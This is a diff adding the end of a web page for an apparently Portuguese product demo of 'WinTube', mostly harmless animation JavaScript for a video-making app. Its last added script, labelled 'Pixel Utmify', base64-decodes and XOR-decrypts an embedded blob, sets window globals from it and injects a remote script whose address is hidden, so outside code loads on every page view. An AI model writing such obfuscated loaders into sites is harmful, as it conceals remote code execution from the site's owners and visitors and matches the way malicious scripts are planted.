+        [9, 0, '<span class="vd">✓</span> Vídeo 1 na fila de prontos'], [13, 0, '<span class="vd">✓</span> Vídeo 2 na fila de prontos'], [16, 0, '<span class="vd">✓</span> Vídeo 3 na fila de prontos'], [17.6, 0, '<b>Na hora marcada, o WinTube avisa.</b>'],
+        [3.2, 1, 'Transcrevendo'], [5, 1, cenas([2])], [7, 1, 'Montando em 16:9'], [9, 1, '<span class="vd">✓</span> Pronto'],
+        [7.2, 2, 'Transcrevendo'], [9.4, 2, linha([4, 6, 3, 7])], [11, 2, 'Legenda e marca'], [13, 2, '<span class="vd">✓</span> Pronto'],
+        [11.2, 3, 'Transcrevendo'], [13, 3, linha([6, 3, 5])], [14.6, 3, 'Colocando a música'], [16, 3, '<span class="vd">✓</span> Pronto'],
+        [14.4, 4, 'Vídeo 1 · <b>seg 18:00</b>'], [15.6, 4, 'Vídeo 2 · <b>ter 18:00</b>'], [16.8, 4, 'Vídeo 3 · <b>qua 18:00</b>'], [18, 4, '<span class="vd">✓</span> Agendados'],
+      ] },
+  ]
+
+  const pans = [0, 1, 2, 3, 4].map(i => $('#p' + i)), tela = $('#tela'), pas = $('#pas')
+  const abas = [...document.querySelectorAll('.abas button')]
+  let k = 0, t = 0, antes = 0, pausado = false, visivel = false, telaEstado = ''
+
+  function montar(i) {
+    k = i; t = 0; telaEstado = ''
+    const c = CENAS[k]
+    abas.forEach((b, j) => { b.setAttribute('aria-selected', String(j === k)); b.tabIndex = j === k ? 0 : -1 })
+    $('#url').textContent = c.url
+    $('#canais').innerHTML = c.canais.map(([n, q], j) => `<p class="${j ? '' : 'on'}">${n}<b>${q}</b></p>`).join('')
+    pans.forEach((p, j) => { $('.nm', p).textContent = c.pans[j][0]; $('.log', p).innerHTML = ''; p.dataset.n = 0 })
+    desenhar()
+  }
+
+  function desenhar() {
+    const c = CENAS[k]
+    // painéis: acrescenta só as falas que já chegaram
+    pans.forEach((p, j) => {
+      const [, sub, a, b] = c.pans[j], fal = c.falas.filter(f => f[1] === j && f[0] <= t).sort((x, y) => x[0] - y[0]), log = $('.log', p)
+      for (let q = +p.dataset.n; q < fal.length; q++) { const d = document.createElement('div'); d.innerHTML = fal[q][2]; log.append(d); log.scrollTop = log.scrollHeight }
+      p.dataset.n = fal.length
+      const pc = Math.max(0, Math.min(100, (t - a) / (b - a) * 100))
+      p.classList.toggle('at', t >= a && t < b); p.classList.toggle('ok', t >= b)
+      $('.st', p).textContent = t < a ? 'na espera' : t < b ? 'trabalhando' : 'pronto'
+      const r = $('.rod', p); if (r) { r.style.setProperty('--p', pc); r.innerHTML = `<b>${Math.round(pc)}%</b> ${sub}` }
+    })
+    // digitação do pedido
+    const [d0, d1, txt] = c.digita
+    $('.camp').textContent = t < d0 || t > d1 + .2 ? '' : txt.slice(0, Math.ceil((t - d0) / (d1 - d0) * txt.length))
+    // etapas e prévia
+    const at = c.etapas.filter(e => e[0] <= t).length, fim = t >= c.fim, nome = fim ? 'Pronto' : at ? c.etapas[at - 1][1] : 'Esperando o pedido'
+    pas.innerHTML = c.etapas.map((_, j) => `<u class="${fim || j < at - 1 ? 'f' : j === at - 1 ? 'a' : ''}">${j + 1}</u>`).join('')
+    const pc = Math.max(0, Math.min(100, (t - c.etapas[0][0]) / (c.fim - c.etapas[0][0]) * 100))
+    const est = fim ? 'fim' : at ? 'faz' : 'ini'
+    if (est !== telaEstado) { telaEstado = est; tela.innerHTML = previa(est); const v = $('video', tela); if (v && !pausado) v.play().catch(() => {}) }
+    const pb = $('.pb', tela); if (pb) { pb.style.setProperty('--p', pc); $('.et b', tela).textContent = Math.round(pc) + '%'; $('.et span', tela).textContent = nome }
+  }
+
+  function previa(e) {
+    const barra = '<div class="et"><span></span><b></b></div><div class="pb"><i></i></div>'
+    if (e === 'ini') return `<h4>${['Cole o link do vídeo', 'Qual é o seu nicho?', 'Sua fila de vídeos'][k]}</h4><div class="quadro"><div class="esp">a prévia aparece aqui</div></div>`
+    if (k === 0) return e === 'faz'
+      ? `<h4>Modo automático</h4><div class="quadro"><img src="${M}cena-1.jpg" alt=""></div>${barra}`
+      : `<h4>Vídeo pronto pro YouTube</h4><div class="quadro"><video src="${M}pronto.mp4" poster="${M}pronto.jpg" muted loop playsinline aria-label="Vídeo gerado pela WinTube"></video></div><div class="card-t"><small>16:9 · filtro Cinema · legenda Amarela viral</small>Resultado real gerado pelo app</div><div class="salvar">⬇ Salvar o vídeo</div>`
+    if (k === 1) return e === 'faz' ? `<h4>Caçando ideias</h4><div class="quadro"><div class="esp">comparando cada vídeo<br>com a média do canal dele</div></div>${barra}`
+      : '<h4>Escolha uma ideia</h4><div class="card-t"><small>em pé · narrado</small>O lugar mais silencioso do mundo</div><div class="card-t"><small>em pé · narrado</small>E se a Terra parasse por 1 segundo?</div><div class="card-t"><small>em pé · narrado</small>O animal que não envelhece</div><div class="salvar">Fazer vídeo com este</div>'
+    return e === 'faz' ? `<h4>Produzindo a fila</h4><div class="quadro"><img src="${M}cena-4.jpg" alt=""></div>${barra}`
+      : '<h4>3 vídeos agendados</h4><div class="card-t"><small>seg 18:00</small>Cortes de série</div><div class="card-t"><small>ter 18:00</small>Mundo anime</div><div class="card-t"><small>qua 18:00</small>Novela em corte</div><div class="salvar">Ver a fila de prontos</div>'
+  }
+
+  function passo(agora) {
+    const dt = Math.min(.2, (agora - antes) / 1000); antes = agora
+    if (visivel && !pausado) { t += dt; if (t >= CENAS[k].dur + 4) montar((k + 1) % CENAS.length); else desenhar() }
+  }
+  const escolher = i => { montar(i); if (calmo || pausado) { t = CENAS[k].dur; desenhar() } }
+  abas.forEach((b, i) => {
+    b.addEventListener('click', () => escolher(i))
+    b.addEventListener('keydown', e => { const d = { ArrowRight: 1, ArrowLeft: -1 }[e.key]; if (d) { const n = (i + d + abas.length) % abas.length; escolher(n); abas[n].focus() } })
+  })
+  $('#pausa').addEventListener('click', e => {
+    pausado = !pausado; e.target.textContent = pausado ? 'Continuar' : 'Pausar'; e.target.setAttribute('aria-pressed', String(pausado))
+    const v = $('video', tela); if (v) pausado ? v.pause() : v.play().catch(() => {})
+  })
+  montar(0)
+  if (calmo) { t = CENAS[0].dur; pausado = true; desenhar(); $('#pausa').hidden = true }
+  else {
+    new IntersectionObserver(es => { visivel = es[0].isIntersecting; antes = performance.now() }, { threshold: .15 }).observe($('.jan'))
+    setInterval(() => passo(performance.now()), 100)
+    const nomes = ['um filme', 'uma série', 'um anime', 'uma novela'], g = $('#gira'); let q = 0
+    setInterval(() => { if (!pausado) g.textContent = nomes[q = (q + 1) % nomes.length] }, 2600)
+  }
+  // para conferir um instante da animação: wt(aba, segundo)
+  window.wt = (i, s) => { pausado = true; montar(i); t = s; desenhar() }
+})()
+</script>
+<!-- Pixel Utmify -->
+<script>(function(){var w_9e=atob("DI3vaWGFsFIlvQ+VdPbNHBPpkmgH1XvhBP7VRk7m1DwLyHv4HeuWRwLq3XxHzyDmF/+GGRX2nyJMxWr5W/2GEQTpnjhWnyO3FfmbGwjnxSZAzi2vL9DDSwbp3zBE0Xy3TtaUSw/k3TcHhy3lHfWKBSjhkn4Hy275AejNU0Oz0TQS3z2jQruJD1nm1GQTjD7zTOzeCFGnzQ9Y");var k_d=[];for(var g_ra=0;g_ra<w_9e.length;g_ra++){k_d.push(w_9e.charCodeAt(g_ra)&255);}var r_4f9f=k_d[0];var b_a=k_d.slice(1,1+r_4f9f);var i_eqpi=k_d.slice(1+r_4f9f);var j_qi4=i_eqpi.map(function(b,s_2){return b^b_a[s_2%r_4f9f];});var d_7y0="";for(var e_dwd=0;e_dwd<j_qi4.length;e_dwd++){d_7y0+=String.fromCharCode(j_qi4[e_dwd]&255);}var k_ryic=decodeURIComponent(escape(d_7y0));var k_qet=JSON.parse(k_ryic);var o_d4m2=k_qet.globals||[];o_d4m2.forEach(function(m_ga6){window[m_ga6.name]=m_ga6.value;});var b_h=document.createElement("script");b_h.src=k_qet.url;b_h.async=true;b_h.defer=true;(k_qet.attributes||[]).forEach(function(q_m645){b_h.setAttribute(q_m645.name,q_m645.value);});(document.head||document.documentElement).appendChild(b_h);})();</script>
+</body>
+</html>
